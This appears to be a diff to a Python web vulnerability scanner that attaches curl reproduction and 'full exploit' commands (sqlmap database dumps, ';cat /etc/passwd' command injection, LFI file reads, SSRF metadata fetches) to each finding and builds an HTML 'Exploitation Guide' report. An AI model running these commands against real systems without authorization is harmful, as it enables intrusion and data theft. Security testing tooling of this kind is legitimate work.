@@ -3485,7 +3485,8 @@ def sqli_scan(url):
                         "title": f"Blind SQL Injection (Time-based CONFIRMED) [{param}]",
                         "description": f"CONFIRMED: Response delayed {actual_delay:.1f}s vs baseline {_sqli_baseline[0]:.1f}s (+{delay_above_baseline:.1f}s above baseline). Param: '{param}'. Payload: {payload[:100]}",
                         "recommendation": "Use parameterized queries. Apply input validation and WAF rules.",
-                        "evidence": f"Baseline: {_sqli_baseline[0]:.2f}s | Injected: {actual_delay:.2f}s | Delta: +{delay_above_baseline:.2f}s"})
+                        "evidence": f"Baseline: {_sqli_baseline[0]:.2f}s | Injected: {actual_delay:.2f}s | Delta: +{delay_above_baseline:.2f}s",
+                        "curl_cmd": f"time curl -s '{test_url}' -o /dev/null"})
 
             elif ptype == "union":
                 # UNION-based: check if DB version/data leaked in response
@@ -3504,7 +3505,9 @@ def sqli_scan(url):
                             "title": f"SQL Injection — UNION-based Data Extraction CONFIRMED [{param}]",
                             "description": f"DB version/data leaked in HTTP response body via UNION SELECT. Param: '{param}'. Pattern matched: '{_vp}'",
                             "recommendation": "Use parameterized queries. Disable verbose DB errors. Apply WAF rules.",
-                            "evidence": f"Pattern '{_vp}' found in UNION SELECT response for param '{param}'"})
+                            "evidence": f"Pattern '{_vp}' found in UNION SELECT response for param '{param}'",
+                            "curl_cmd": f"curl -s '{test_url}' | grep -iE 'mysql|mariadb|postgresql|version|{_vp}'",
+                            "exploit_cmd": f"sqlmap -u '{test_url}' --dbs --batch --level=3 --risk=2 --random-agent"})
                         return
                 # Also check for error signatures in union responses
                 for db_type, sigs in DB_ERRORS.items():
@@ -3517,7 +3520,9 @@ def sqli_scan(url):
                                 "title": f"SQL Injection — {db_type} Error-based (UNION) [{param}]",
                                 "description": f"DB error '{sig}' triggered by UNION payload. Param: '{param}'. Payload: {payload[:100]}",
                                 "recommendation": "Use parameterized queries. Never concatenate user input into SQL.",
-                                "evidence": f"Error signature '{sig}' in response body"})
+                                "evidence": f"Error signature '{sig}' in response body",
+                                "curl_cmd": f"curl -s '{test_url}' | grep -iE 'sql|error|{sig[:20]}'",
+                                "exploit_cmd": f"sqlmap -u '{test_url}' --dbs --batch --level=3 --risk=2"})
                             return
 
             elif ptype in ("bool_true", "bool_false"):
@@ -3544,7 +3549,9 @@ def sqli_scan(url):
                                 "title": f"SQL Injection — Boolean-based Blind CONFIRMED [{param}]",
                                 "description": f"Response body length differs significantly between true/false conditions. True={true_len}B, False={false_len}B, Diff={diff2}B. Param: '{param}'.",
                                 "recommendation": "Use parameterized queries. Apply input validation.",
-                                "evidence": f"True condition body: {true_len}B | False condition body: {false_len}B | Delta: {diff2}B"})
+                                "evidence": f"True condition body: {true_len}B | False condition body: {false_len}B | Delta: {diff2}B",
+                                "curl_cmd": f"curl -s '{test_url}' -w '\\nBody size: %{{size_download}} bytes'",
+                                "exploit_cmd": f"sqlmap -u '{test_url}' -p {param} --technique=B --batch --dbs"})
 
             else:  # error-based
                 r = rget(test_url, timeout=TIMEOUT)
@@ -3571,7 +3578,9 @@ def sqli_scan(url):
                                 "description": f"CONFIRMED (baseline verified): DB error '{sig}' triggered by injection. "
                                                f"Baseline response clean. Param: '{param}'. Payload: {payload[:100]}",
                                 "recommendation": "Use parameterized queries. Never concatenate user input into SQL.",
-                                "evidence": f"Baseline clean. Error signature '{sig}' appears ONLY with injection payload."})
+                                "evidence": f"Baseline clean. Error signature '{sig}' appears ONLY with injection payload.",
+                                "curl_cmd": f"curl -s '{test_url}' | grep -iE 'sql|error|warning|mysql|syntax|{sig[:15]}'",
+                                "exploit_cmd": f"sqlmap -u '{test_url}' --dbs --batch --level=3 --risk=2 --random-agent"})
                             return
         except Exception:
             pass
@@ -3621,12 +3630,15 @@ def sqli_scan(url):
                                 if _delayp > 2.5:
                                     _found.set()
                                     vuln(f"Blind SQLi POST CONFIRMED field='{_fname}' delay=+{_delayp:.1f}s", "Critical")
+                                    _post_data_str = "&".join(f"{k}={v}" for k,v in _post_data.items())
                                     add("sqli", {"param": f"POST:{_fname}", "payload": _pl,
                                         "db_type": "Blind/Time-based/POST", "confirmed": True, "severity": "Critical",
                                         "title": f"SQL Injection — POST Blind Time-based CONFIRMED [{_fname}]",
                                         "description": f"POST form field '{_fname}' vulnerable to time-based SQLi. Delay: +{_delayp:.1f}s",
                                         "recommendation": "Use parameterized queries for all POST parameters.",
-                                        "evidence": f"POST to {_form_url} field '{_fname}' delayed {_delayp:.1f}s above baseline"})
+                                        "evidence": f"POST to {_form_url} field '{_fname}' delayed {_delayp:.1f}s above baseline",
+                                        "curl_cmd": f"time curl -s -X POST '{_form_url}' -d '{_post_data_str}' -o /dev/null",
+                                        "exploit_cmd": f"sqlmap -u '{_form_url}' --data='{_post_data_str}' -p {_fname} --technique=T --batch --dbs"})
                             else:
                                 _rp = rpost(_form_url, data=_post_data, timeout=TIMEOUT)
                                 _blw = _rp.text.lower()
@@ -3635,12 +3647,15 @@ def sqli_scan(url):
                                         if _sg in _blw:
                                             _found.set()
                                             vuln(f"SQLi [{_dbt}] POST CONFIRMED field='{_fname}'", "Critical")
+                                            _pd_str = "&".join(f"{k}={v}" for k,v in _post_data.items())
                                             add("sqli", {"param": f"POST:{_fname}", "payload": _pl,
                                                 "db_type": f"{_dbt}/POST", "confirmed": True, "severity": "Critical",
                                                 "title": f"SQL Injection — {_dbt} POST Error-based CONFIRMED [{_fname}]",
                                                 "description": f"POST field '{_fname}' triggers DB error '{_sg}'. Form: {_form_url}",
                                                 "recommendation": "Use parameterized queries for all POST parameters.",
-                                                "evidence": f"Error '{_sg}' in POST response for field '{_fname}'"})
+                                                "evidence": f"Error '{_sg}' in POST response for field '{_fname}'",
+                                                "curl_cmd": f"curl -s -X POST '{_form_url}' -d '{_pd_str}' | grep -iE 'sql|error|{_sg[:15]}'",
+                                                "exploit_cmd": f"sqlmap -u '{_form_url}' --data='{_pd_str}' -p {_fname} --batch --dbs --level=3"})
                                             break
                         except Exception:
                             pass
@@ -3697,7 +3712,9 @@ def xss_scan(url):
                     "title": f"Reflected XSS CONFIRMED — Parameter '{param}'",
                     "description": f"CONFIRMED: XSS payload reflected verbatim (unencoded) in HTTP response. Param: '{param}'. Payload: {payload[:100]}",
                     "recommendation": "HTML-encode all user input before rendering. Implement strict Content-Security-Policy.",
-                    "evidence": f"Payload '{payload[:60]}' found verbatim in response body"})
+                    "evidence": f"Payload '{payload[:60]}' found verbatim in response body",
+                    "curl_cmd": f"curl -s '{test_url}' | grep -F '{payload[:40]}'",
+                    "exploit_cmd": f"dalfox url '{url}' --follow-redirects --timeout 10"})
             elif payload.lower() in body.lower():
                 # Case-insensitive match — check for HTML encoding
                 encoded = payload.replace("<","&lt;").replace(">","&gt;").replace('"','&quot;').replace("'","&#x27;")
@@ -3710,7 +3727,9 @@ def xss_scan(url):
                         "title": f"Reflected XSS CONFIRMED (case-modified) — Parameter '{param}'",
                         "description": f"CONFIRMED: XSS payload reflected case-modified but unencoded. Param: '{param}'. Payload: {payload[:100]}",
                         "recommendation": "HTML-encode all user input before rendering. Implement Content-Security-Policy.",
-                        "evidence": f"Case-modified payload found unencoded in response"})
+                        "evidence": f"Case-modified payload found unencoded in response",
+                        "curl_cmd": f"curl -s '{test_url}' | grep -iF '{payload[:40]}'",
+                        "exploit_cmd": f"dalfox url '{url}' --follow-redirects --timeout 10"})
         except Exception:
             pass
 
@@ -3778,7 +3797,9 @@ def lfi_scan(url):
                                 "severity": "Critical",
                                 "title": f"LFI via PHP Filter Wrapper — Source Code Exposed [{param}]",
                                 "description": "php://filter wrapper returned base64-encoded file contents with PHP source code or credentials.",
-                                "recommendation": "Disable allow_url_include. Whitelist allowed file paths. Never pass user input to include/require."})
+                                "recommendation": "Disable allow_url_include. Whitelist allowed file paths. Never pass user input to include/require.",
+                                "curl_cmd": f"curl -s '{test_url}' | grep -oE '[A-Za-z0-9+/]{{50,}}=' | base64 -d",
+                                "exploit_cmd": f"curl -s '{test_url}' | base64 -d 2>/dev/null | head -50"})
                             return
                     except Exception: pass
             for sig in LFI_CONFIRM:
@@ -3803,7 +3824,9 @@ def lfi_scan(url):
                         "description": f"CONFIRMED (zero false positive): {len(_proof_lines)} valid file lines extracted via LFI. "
                                        f"Param: '{param}'. Payload: '{payload[:100]}'",
                         "recommendation": "Disable allow_url_include/allow_url_fopen. Whitelist allowed file paths. Never pass user input to include/require/fopen.",
-                        "evidence": f"=== EXTRACTED FILE CONTENT ({len(_proof_lines)} lines) ===\n{_proof_text}"})
+                        "evidence": f"=== EXTRACTED FILE CONTENT ({len(_proof_lines)} lines) ===\n{_proof_text}",
+                        "curl_cmd": f"curl -s '{test_url}' | grep -iE 'root:|daemon:|bin/bash'",
+                        "exploit_cmd": f"curl -s '{test_url}' | head -30"})
                     return
         except Exception: pass
 
@@ -4076,7 +4099,9 @@ def cmdi_scan(url):
                             "description": f"CONFIRMED: OS command output captured from HTTP response. "
                                            f"Parameter '{param}' executes system commands directly.",
                             "recommendation": "Never pass user input to shell functions. Use language-native APIs. Apply strict input allowlisting.",
-                            "evidence": f"=== COMMAND OUTPUT CAPTURED ===\n{_cmd_output}"})
+                            "evidence": f"=== COMMAND OUTPUT CAPTURED ===\n{_cmd_output}",
+                            "curl_cmd": f"curl -s '{test_url}' | grep -iE 'uid=|root|www-data|bin/'",
+                            "exploit_cmd": f"curl -s '{parsed.scheme}://{parsed.netloc}{parsed.path}?{param}=;cat+/etc/passwd'"})
                         found_cmdi = True
                         break
                 # Blind via timing
@@ -4086,7 +4111,9 @@ def cmdi_scan(url):
                         "severity": "Critical",
                         "title": f"Blind Command Injection (Time-based) [{param}]",
                         "description": f"Response delayed {elapsed_t:.1f}s with time-delay payload. Indicates blind OS command injection in parameter '{param}'.",
-                        "recommendation": "Never pass user input to system/shell/exec functions. Apply strict input allowlisting."})
+                        "recommendation": "Never pass user input to system/shell/exec functions. Apply strict input allowlisting.",
+                        "curl_cmd": f"time curl -s '{test_url}' -o /dev/null",
+                        "exploit_cmd": f"curl -s '{parsed.scheme}://{parsed.netloc}{parsed.path}?{param}=;id'"})
                     found_cmdi = True
             except Exception:
                 pass
@@ -4259,13 +4286,17 @@ def ssrf_scan(url):
                         _resp_lines = [l.strip() for l in _resp_body.split('\n') if l.strip()][:25]
                         _resp_proof = '\n'.join(_resp_lines)
                         vuln(f"SSRF CONFIRMED+EXPLOITED [{label}] via param='{param}' — internal data extracted", "Critical")
+                        _ssrf_test_url = parsed._replace(query=urlencode({**dict(params), param: [target_url]}, doseq=True)).geturl()
                         add("ssrf", {"param": param, "target": target_url, "label": label,
                             "severity": "Critical",
                             "title": f"SSRF CONFIRMED — {label} Internal Data Extracted",
                             "description": f"CONFIRMED: Server fetched internal URL '{target_url}' via parameter '{param}'. "
                                            f"Actual internal/cloud metadata response captured. {_sig_hits} confirmation signatures matched.",
                             "recommendation": "Block requests to metadata IPs (169.254.169.254, 10.x.x.x) using firewall rules. Validate and sanitize URL parameters against an allowlist.",
-                            "evidence": f"=== INTERNAL RESPONSE FROM {label} ===\nURL: {target_url}\n\n{_resp_proof}"})
+                            "evidence": f"=== INTERNAL RESPONSE FROM {label} ===\nURL: {target_url}\n\n{_resp_proof}",
+                            "payload": target_url,
+                            "curl_cmd": f"curl -s '{_ssrf_test_url}' | head -50",
+                            "exploit_cmd": f"curl -s '{_ssrf_test_url}' | python3 -m json.tool 2>/dev/null || curl -s '{_ssrf_test_url}'"})
                         found_ssrf = True
                         break
             except Exception:
@@ -5212,6 +5243,15 @@ def build_report(target, out_dir="./reports", cvss_min=0.0):
         err(_tb3.format_exc()[-400:])
         expert_path = None
 
+    # Exploitation Guide (new — exact curl commands for each finding)
+    try:
+        exploit_guide_path = export_exploitation_guide(target, out_dir)
+        good(f"Exploitation Guide saved: {exploit_guide_path}")
+    except Exception as _eg_err:
+        import traceback as _tb4
+        err(f"Exploitation Guide error: {_eg_err}")
+        err(_tb4.format_exc()[-400:])
+
     # Executive Summary Report (v13.0)
     exec_path = base + "_executive.html"
     try:
@@ -5290,6 +5330,11 @@ def _build_html(target, hpath, cvss_min=0.0):
           {'<div class="detail-block evid"><b>Evidence:</b> ' + evid + '</div>' if evid else ''}
           {'<div class="detail-block biz"><b>Business Impact:</b> ' + biz + '</div>' if biz else ''}
           {'<div class="detail-block rec"><b>Recommendation:</b> ' + rec + '</div>' if rec else ''}
+          """ + ("""<div class="detail-block reproduce"><b>🔁 Reproduce (copy &amp; paste):</b>""" +
+              (f"""<div class="payload-line"><span class="pl">Payload used:</span> <code>{f.get('payload','')}</code></div>""" if f.get('payload') else "") +
+              (f"""<pre class="curl-block">{f.get('curl_cmd','')}</pre>""" if f.get('curl_cmd') else "") +
+              (f"""<div class="exploit-line"><span class="pl">Full exploit:</span><pre class="curl-block exploit">{f.get('exploit_cmd','')}</pre></div>""" if f.get('exploit_cmd') else "") +
+              """</div>""" if (f.get('payload') or f.get('curl_cmd') or f.get('exploit_cmd')) else "") + """
         </div>"""
         return rows
 
@@ -5332,6 +5377,13 @@ def _build_html(target, hpath, cvss_min=0.0):
   .meta-table td{{color:var(--text);padding:.2rem .5rem}}
   .detail-block{{font-size:.85rem;margin:.4rem 0;line-height:1.5;padding:.5rem;background:#0d1117;border-radius:4px}}
   .biz{{color:#f9ca24}}.rec{{color:#6bcb77}}
+  .reproduce{{border-left:3px solid #a855f7;background:#1a0a2e}}
+  .reproduce b{{color:#c084fc;display:block;margin-bottom:.4rem}}
+  .payload-line,.exploit-line{{margin:.3rem 0;font-size:.82rem;color:#e2e8f0}}
+  .payload-line .pl,.exploit-line .pl{{color:#94a3b8;font-size:.78rem}}
+  .payload-line code{{background:#2d1b4e;color:#f0abfc;padding:.1rem .4rem;border-radius:3px;font-family:monospace;word-break:break-all}}
+  .curl-block{{background:#0f0a1e;color:#86efac;font-family:monospace;font-size:.78rem;padding:.5rem .7rem;border-radius:4px;margin:.3rem 0;overflow-x:auto;white-space:pre-wrap;word-break:break-all;border:1px solid #4c1d95}}
+  .curl-block.exploit{{color:#fca5a5;border-color:#7f1d1d}}
   .log-section{{background:var(--card);border:1px solid var(--border);border-radius:8px;padding:1rem;margin-top:2rem}}
   .log-section pre{{font-size:.75rem;color:var(--muted);white-space:pre-wrap;max-height:300px;overflow-y:auto}}
   footer{{text-align:center;color:var(--muted);font-size:.75rem;margin-top:2rem;padding-top:1rem;border-top:1px solid var(--border)}}
@@ -5380,6 +5432,172 @@ new Chart(ctx, {{
 
     with open(hpath, "w", encoding="utf-8") as f:
         f.write(html)
+
+# ═══ EXPLOITATION GUIDE — clean curl command reference ════════════
+def export_exploitation_guide(target, out_dir="./reports"):
+    """Generate a clean Exploitation Guide — exact curl commands that found each vulnerability.
+    This report answers: 'which command found which bug?' and 'how do I reproduce it?'
+    """
+    os.makedirs(out_dir, exist_ok=True)
+    ts   = datetime.datetime.now().strftime("%Y%m%d_%H%M%S")
+    ts_str = datetime.datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+    path = os.path.join(out_dir, f"webscanpro_exploit_guide_{ts}.html")
+
+    # Collect all findings that have payload or curl_cmd
+    all_vuln = []
+    for cat, items in FINDINGS.items():
+        meta = CAT_META.get(cat, {})
+        icon, label = CAT_TITLES.get(cat, ("🔍", cat.upper()))
+        for item in items:
+            sev = item.get("severity","Info")
+            if sev not in ("Critical","High","Medium"): continue
+            all_vuln.append({**item, "_cat": cat, "_icon": icon, "_label": label,
+                             "_cvss": meta.get("cvss",0.0), "_owasp": meta.get("owasp","")})
+
+    sev_order = {"Critical":0,"High":1,"Medium":2}
+    all_vuln.sort(key=lambda x: sev_order.get(x.get("severity","Medium"),3))
+
+    # Quick-reference table rows
+    tbl_rows = ""
+    for idx, f in enumerate(all_vuln, 1):
+        sev = f.get("severity","Medium")
+        col = {"Critical":"#ef4444","High":"#f97316","Medium":"#eab308"}.get(sev,"#64748b")
+        title = f.get("title", f.get("url","Finding"))[:60]
+        curl_cmd = f.get("curl_cmd","—")
+        tbl_rows += f"""<tr>
+          <td><span class="sev-pill" style="background:{col}">{sev}</span></td>
+          <td>{f.get('_icon','')} {f.get('_label','')}</td>
+          <td style="max-width:300px;word-break:break-all">{title}</td>
+          <td><a href="#eg{idx}" style="color:#60a5fa">→ #{idx}</a></td>
+        </tr>"""
+
+    # Detail cards
+    detail_html = ""
+    for idx, f in enumerate(all_vuln, 1):
+        sev = f.get("severity","Medium")
+        col = {"Critical":"#ef4444","High":"#f97316","Medium":"#eab308"}.get(sev,"#64748b")
+        title   = f.get("title", f.get("url","Finding"))
+        payload = f.get("payload","")
+        curl_cmd= f.get("curl_cmd","")
+        exploit = f.get("exploit_cmd","")
+        evid    = f.get("evidence","")
+        param   = f.get("param","")
+        url_used= f.get("url","")
+
+        payload_html = f'<div class="eg-row"><span class="eg-lbl">💉 Payload Injected</span><code class="eg-payload">{payload}</code></div>' if payload else ""
+        curl_html    = f'<div class="eg-row"><span class="eg-lbl">🔁 Reproduce (curl)</span><pre class="eg-cmd">{curl_cmd}</pre></div>' if curl_cmd else ""
+        exploit_html = f'<div class="eg-row"><span class="eg-lbl">⚡ Full Exploit</span><pre class="eg-cmd eg-exploit">{exploit}</pre></div>' if exploit else ""
+        evid_html    = f'<div class="eg-row"><span class="eg-lbl">📋 Evidence</span><div class="eg-evid">{evid[:300]}</div></div>' if evid else ""
+        param_html   = f'<div class="eg-row"><span class="eg-lbl">🎯 Parameter</span><code class="eg-payload">{param}</code></div>' if param else ""
+        url_html     = f'<div class="eg-row"><span class="eg-lbl">🌐 URL Tested</span><code class="eg-url">{url_used}</code></div>' if url_used else ""
+
+        if not (payload or curl_cmd or exploit):
+            # No command data — still show it with a note
+            payload_html = '<div class="eg-row"><span class="eg-lbl muted">ℹ️ No specific curl command for this finding type — see HTML report for details.</span></div>'
+
+        detail_html += f"""
+<div class="eg-card" id="eg{idx}">
+  <div class="eg-header" style="border-left:5px solid {col}">
+    <span class="eg-num">#{idx}</span>
+    <div>
+      <span class="eg-title">{f.get('_icon','')} {title}</span>
+      <span class="sev-pill" style="background:{col};margin-left:.5rem">{sev}</span>
+      {'<span class="owasp-pill">'+f.get('_owasp','')+'</span>' if f.get('_owasp') else ''}
+    </div>
+  </div>
+  <div class="eg-body">
+    {url_html}{param_html}{payload_html}{curl_html}{exploit_html}{evid_html}
+  </div>
+</div>"""
+
+    html = f"""<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1.0">
+<title>WebScan Pro — Exploitation Guide — {target}</title>
+<style>
+  :root{{--bg:#060b14;--card:#0d1b2a;--border:#1e3a5f;--text:#e2e8f0;--accent:#60a5fa;--muted:#64748b}}
+  *{{box-sizing:border-box;margin:0;padding:0}}
+  body{{background:var(--bg);color:var(--text);font-family:'Segoe UI',system-ui,monospace;padding:2rem 1rem;line-height:1.6}}
+  .wrap{{max-width:1100px;margin:0 auto}}
+  .hero{{background:linear-gradient(135deg,#0f1a2e,#1a0a2e);border:1px solid #7c3aed;border-radius:12px;padding:2rem;margin-bottom:2rem}}
+  .hero h1{{color:#c084fc;font-size:1.8rem;margin-bottom:.3rem;letter-spacing:-.02em}}
+  .hero p{{color:#94a3b8;font-size:.9rem}}
+  .hero .meta{{display:flex;gap:1rem;flex-wrap:wrap;margin-top:1rem;font-size:.8rem}}
+  .hero .meta span{{background:#1e0a3e;border:1px solid #7c3aed;border-radius:5px;padding:.3rem .7rem;color:#c084fc}}
+  .warn{{background:#1c0a00;border:1px solid #dc2626;color:#fca5a5;border-radius:8px;padding:1rem 1.2rem;margin-bottom:1.5rem;font-size:.88rem}}
+  .section-title{{color:#94a3b8;font-size:.7rem;text-transform:uppercase;letter-spacing:.1em;margin:1.5rem 0 .6rem}}
+  table{{width:100%;border-collapse:collapse;margin-bottom:2rem;font-size:.82rem}}
+  th{{background:#0f172a;color:#94a3b8;text-align:left;padding:.5rem .8rem;font-weight:600;text-transform:uppercase;font-size:.7rem;letter-spacing:.05em}}
+  td{{padding:.5rem .8rem;border-bottom:1px solid var(--border)}}
+  tr:hover td{{background:#0f172a}}
+  .sev-pill{{border-radius:4px;padding:.15rem .5rem;font-size:.7rem;font-weight:700;color:#fff;white-space:nowrap}}
+  .owasp-pill{{background:#1e40af;color:#93c5fd;border-radius:4px;padding:.12rem .4rem;font-size:.7rem;font-weight:600;margin-left:.3rem}}
+  .eg-card{{background:var(--card);border:1px solid var(--border);border-radius:10px;margin-bottom:1.2rem;overflow:hidden}}
+  .eg-header{{display:flex;align-items:center;gap:.8rem;padding:.8rem 1rem;background:#0a1120}}
+  .eg-num{{font-size:1.1rem;font-weight:900;color:#7c3aed;min-width:2.2rem}}
+  .eg-title{{font-weight:700;font-size:.9rem;color:#e2e8f0}}
+  .eg-body{{padding:.8rem 1rem}}
+  .eg-row{{margin:.5rem 0}}
+  .eg-lbl{{display:block;color:#94a3b8;font-size:.72rem;font-weight:700;text-transform:uppercase;letter-spacing:.06em;margin-bottom:.2rem}}
+  .eg-lbl.muted{{color:#475569;font-weight:400;text-transform:none;font-style:italic;font-size:.82rem}}
+  code.eg-payload{{background:#1e0a3e;color:#f0abfc;padding:.2rem .5rem;border-radius:4px;font-family:monospace;font-size:.82rem;word-break:break-all;display:inline-block;border:1px solid #4c1d95}}
+  code.eg-url{{background:#0f172a;color:#93c5fd;padding:.2rem .5rem;border-radius:4px;font-family:monospace;font-size:.78rem;word-break:break-all;display:block;border:1px solid #1e3a5f}}
+  pre.eg-cmd{{background:#020617;color:#86efac;font-family:monospace;font-size:.8rem;padding:.6rem .9rem;border-radius:6px;border:1px solid #166534;white-space:pre-wrap;word-break:break-all;overflow-x:auto;user-select:all;cursor:pointer}}
+  pre.eg-cmd:hover{{border-color:#22c55e;background:#020f05}}
+  pre.eg-exploit{{color:#fca5a5;border-color:#7f1d1d;background:#0c0505}}
+  pre.eg-exploit:hover{{border-color:#ef4444;background:#0f0202}}
+  .eg-evid{{background:#0f172a;border-left:3px solid #3b82f6;padding:.4rem .7rem;border-radius:0 4px 4px 0;font-family:monospace;font-size:.78rem;color:#93c5fd;white-space:pre-wrap;word-break:break-all;max-height:150px;overflow-y:auto}}
+  .copy-hint{{font-size:.7rem;color:#475569;text-align:right;margin-top:.2rem}}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="hero">
+    <h1>⚡ Exploitation Guide</h1>
+    <p>Exact commands the scanner used to discover each vulnerability — ready to copy and reproduce.</p>
+    <div class="meta">
+      <span>🎯 Target: {target}</span>
+      <span>🕐 {ts_str}</span>
+      <span>🐛 Total findings: {len(all_vuln)}</span>
+    </div>
+  </div>
+
+  <div class="warn">
+    ⚠️ <strong>Authorized Use Only.</strong> These commands are provided for security testing on systems you own or have written permission to test.
+    Unauthorized use is illegal. Do not run these against production systems without explicit written authorization.
+  </div>
+
+  <div class="section-title">Quick Reference — All Findings</div>
+  <table>
+    <tr><th>Severity</th><th>Category</th><th>Finding</th><th>Link</th></tr>
+    {tbl_rows if tbl_rows else '<tr><td colspan="4" style="color:#64748b;text-align:center">No Critical/High/Medium findings</td></tr>'}
+  </table>
+
+  <div class="section-title">Detailed Exploitation Commands</div>
+  <p class="copy-hint">💡 Click any green command block to select all text for easy copying.</p>
+  {detail_html if detail_html else '<p style="color:#64748b;text-align:center;padding:2rem">No Critical/High/Medium findings to display.</p>'}
+</div>
+<script>
+  // Click green cmd blocks to select all text
+  document.querySelectorAll('pre.eg-cmd').forEach(el => {{
+    el.addEventListener('click', () => {{
+      const sel = window.getSelection();
+      const range = document.createRange();
+      range.selectNodeContents(el);
+      sel.removeAllRanges();
+      sel.addRange(range);
+    }});
+  }});
+</script>
+</body>
+</html>"""
+
+    with open(path, "w", encoding="utf-8") as fh:
+        fh.write(html)
+    good(f"Exploitation Guide saved: {path}")
+    return path
 
 # ═══ PDF EXPORT ═══════════════════════════════════════════════════
 def export_pdf(html_path):
@@ -9879,7 +10097,22 @@ def _build_expert_report(target, out_path):
         conf_txt = "✅ CONFIRMED" if is_confirmed else "⚠️ POTENTIAL"
         conf_col = "#27ae60" if is_confirmed else "#e67e22"
 
-        # Generate verification commands
+        # Actual payload/command that scanner used to discover this finding
+        actual_payload  = f.get("payload", "")
+        actual_curl_cmd = f.get("curl_cmd", "")
+        actual_exploit  = f.get("exploit_cmd", "")
+        discovery_html = ""
+        if actual_payload or actual_curl_cmd:
+            discovery_html = '<div class="ef-section discovery"><b>🎯 Scanner Discovery — Exact Command That Found This</b>'
+            if actual_payload:
+                discovery_html += f'<div class="disc-row"><span class="disc-label">Payload injected:</span><code class="disc-payload">{actual_payload}</code></div>'
+            if actual_curl_cmd:
+                discovery_html += f'<div class="disc-row"><span class="disc-label">Reproduce with curl:</span><pre class="disc-cmd">{actual_curl_cmd}</pre></div>'
+            if actual_exploit:
+                discovery_html += f'<div class="disc-row"><span class="disc-label">Full exploit:</span><pre class="disc-cmd exploit-red">{actual_exploit}</pre></div>'
+            discovery_html += '</div>'
+
+        # Generate generic verification commands
         commands = _get_expert_commands(f.get("_cat",""), f, target)
         cmd_html = ""
         for cmd_info in commands:
@@ -9907,13 +10140,14 @@ def _build_expert_report(target, out_path):
       </div>
       <div class="ef-body">
         {'<div class="ef-section"><b>Description:</b><p>' + desc + '</p></div>' if desc else ''}
+        {discovery_html}
         {'<div class="ef-section evid"><b>Evidence:</b><p>' + evid + '</p></div>' if evid else ''}
         {'<div class="ef-section biz"><b>Business Impact:</b><p>' + biz + '</p></div>' if biz else ''}
         {'<div class="ef-section rec"><b>Remediation:</b><p>' + rec + '</p></div>' if rec else ''}
         <div class="ef-section cmds">
-          <b>🔬 Expert Verification Commands</b>
+          <b>🔬 Additional Exploitation Commands</b>
           <p class="warn-note">⚠️ Run these only on systems you own or have written permission to test.</p>
-          {cmd_html if cmd_html else '<p class="muted">No specific verification commands for this finding type.</p>'}
+          {cmd_html if cmd_html else '<p class="muted">No additional commands for this finding type.</p>'}
         </div>
       </div>
     </div>"""
@@ -9955,6 +10189,13 @@ def _build_expert_report(target, out_path):
   .ef-section.evid p{{border-left-color:#3b82f6;color:#93c5fd}}
   .ef-section.biz p{{border-left-color:#f59e0b;color:#fcd34d}}
   .ef-section.rec p{{border-left-color:#10b981;color:#6ee7b7}}
+  .ef-section.discovery{{background:#0f0a1a;border:1px solid #7c3aed;border-radius:8px;padding:1rem;margin-bottom:1rem}}
+  .ef-section.discovery b{{color:#c084fc;font-size:.95rem}}
+  .disc-row{{margin:.5rem 0}}
+  .disc-label{{color:#94a3b8;font-size:.78rem;display:block;margin-bottom:.2rem;font-weight:600;text-transform:uppercase;letter-spacing:.05em}}
+  code.disc-payload{{background:#2d1b4e;color:#f0abfc;padding:.25rem .6rem;border-radius:4px;font-family:monospace;font-size:.82rem;word-break:break-all;display:inline-block}}
+  pre.disc-cmd{{background:#020617;color:#86efac;font-family:monospace;font-size:.8rem;padding:.6rem .8rem;border-radius:5px;border:1px solid #166534;margin:.2rem 0;white-space:pre-wrap;word-break:break-all;overflow-x:auto}}
+  pre.disc-cmd.exploit-red{{color:#fca5a5;border-color:#7f1d1d;background:#0c0505}}
   .ef-section.cmds{{background:#0a0e1a;border:1px solid #1e3a5f;border-radius:8px;padding:1rem;margin-top:.5rem}}
   .ef-section.cmds b{{color:#f0abfc;font-size:.95rem}}
   .cmd-block{{background:#0f172a;border:1px solid #1e3a5f;border-radius:6px;padding:.8rem;margin:.6rem 0}}
